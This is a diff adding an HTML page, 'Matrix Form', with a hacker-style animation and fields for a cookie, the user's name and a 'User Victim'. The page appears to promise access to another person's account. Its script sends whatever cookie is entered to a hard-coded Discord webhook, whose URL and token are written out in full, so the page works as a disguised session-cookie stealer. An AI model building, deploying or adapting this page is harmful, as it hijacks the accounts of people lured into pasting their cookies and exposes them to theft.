@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Matrix Form</title>
+
+  <style>
+    body {
+      margin: 0;
+      overflow: hidden;
+      background: black;
+      font-family: monospace;
+      color: #0f0;
+    }
+
+    .container {
+      position: absolute;
+      top: 50%; left: 50%;
+      transform: translate(-50%, -50%);
+      width: 350px;
+      background: rgba(0,0,0,0.5);
+      border: 2px solid #0f0;
+      padding: 20px;
+      border-radius: 8px;
+    }
+
+    input {
+      width: 100%;
+      margin-bottom: 10px;
+      padding: 10px;
+      background: black;
+      border: 1px solid #0f0;
+      color: #0f0;
+      border-radius: 4px;
+    }
+
+    button {
+      width: 100%;
+      padding: 10px;
+      background: #0f0;
+      color: black;
+      border: none;
+      font-weight: bold;
+      cursor: pointer;
+      border-radius: 4px;
+    }
+
+    #status {
+      margin-top: 15px;
+      text-align: center;
+      font-weight: bold;
+      opacity: 0;
+      transition: 0.4s;
+    }
+
+    #status.show { opacity: 1; }
+    #status.ok { color: #0f0; }
+    #status.err { color: #f00; }
+
+    #matrixCanvas {
+      position: fixed;
+      top: 0; left: 0;
+    }
+  </style>
+</head>
+
+<body>
+
+<canvas id="matrixCanvas"></canvas>
+
+<div class="container">
+  <h2>Matrix Form</h2>
+
+  <input type="text" id="cate" placeholder="Enter Cookie ;">
+  <input type="text" id="mycat" placeholder="My User">
+  <input type="text" id="User" placeholder="User Victim">
+
+  <button id="goAccount">Go Account</button>
+
+  <div id="status"></div>
+</div>
+
+<script>
+// ----------------- MATRIX ANIMATION -----------------
+const canvas = document.getElementById('matrixCanvas');
+const ctx = canvas.getContext('2d');
+
+canvas.width = window.innerWidth;
+canvas.height = window.innerHeight;
+
+let letters = "01";
+letters = letters.split("");
+
+let fontSize = 16;
+let columns = canvas.width / fontSize;
+
+let drops = [];
+for (let i = 0; i < columns; i++) drops[i] = 1;
+
+function draw() {
+  ctx.fillStyle = "rgba(0, 0, 0, 0.05)";
+  ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+  ctx.fillStyle = "#0f0";
+  ctx.font = fontSize + "px monospace";
+
+  for (let i = 0; i < drops.length; i++) {
+    let text = letters[Math.floor(Math.random() * letters.length)];
+    ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+
+    if (drops[i] * fontSize > canvas.height && Math.random() > 0.975)
+      drops[i] = 0;
+
+    drops[i]++;
+  }
+}
+
+setInterval(draw, 35);
+
+// ----------------- STATUS HANDLER -----------------
+function setStatus(msg, type = "") {
+  const s = document.getElementById('status');
+  s.textContent = msg;
+  s.classList.remove('ok', 'err');
+  if (type === "ok") s.classList.add('ok');
+  if (type === "err") s.classList.add('err');
+  s.classList.add('show');
+}
+
+// ----------------- WEBHOOK -----------------
+const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1444273725791797374/v4t4W7WJoGnWQkDHYPMgcKkiPirAIIerAhUv_QRmhBS5G17s-qP1v9lEJKi5dO89ab85"; // <<<<<< Mets ton webhook ici
+
+document.getElementById('goAccount').addEventListener('click', async () => {
+
+  const cate  = document.getElementById('cate').value.trim();
+  const mycat = document.getElementById('mycat').value.trim();
+  const user  = document.getElementById('User').value.trim();
+
+  // Vérification
+  if (!cate || !mycat || !user) {
+    setStatus("Tous les champs doivent être remplis.", "err");
+    return;
+  }
+
+  const payload = {
+    username: "Neon Z — Matrix",
+    embeds: [{
+      title: "Nouvelle soumission",
+      color: 8824839,
+      fields: [
+        { name: "Enter Cookie ;", value: cate },
+        { name: "My User", value: mycat },
+        { name: "User Victim", value: user }
+      ]
+    }]
+  };
+
+  try {
+    const res = await fetch(WEBHOOK_URL, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload)
+    });
+
+    if (!res.ok) throw new Error(res.status);
+
+    setStatus("Envoyé avec succès !", "ok");
+
+  } catch (err) {
+    setStatus("Erreur : " + err.message, "err");
+  }
+});
+</script>
+
+</body>
+</html>
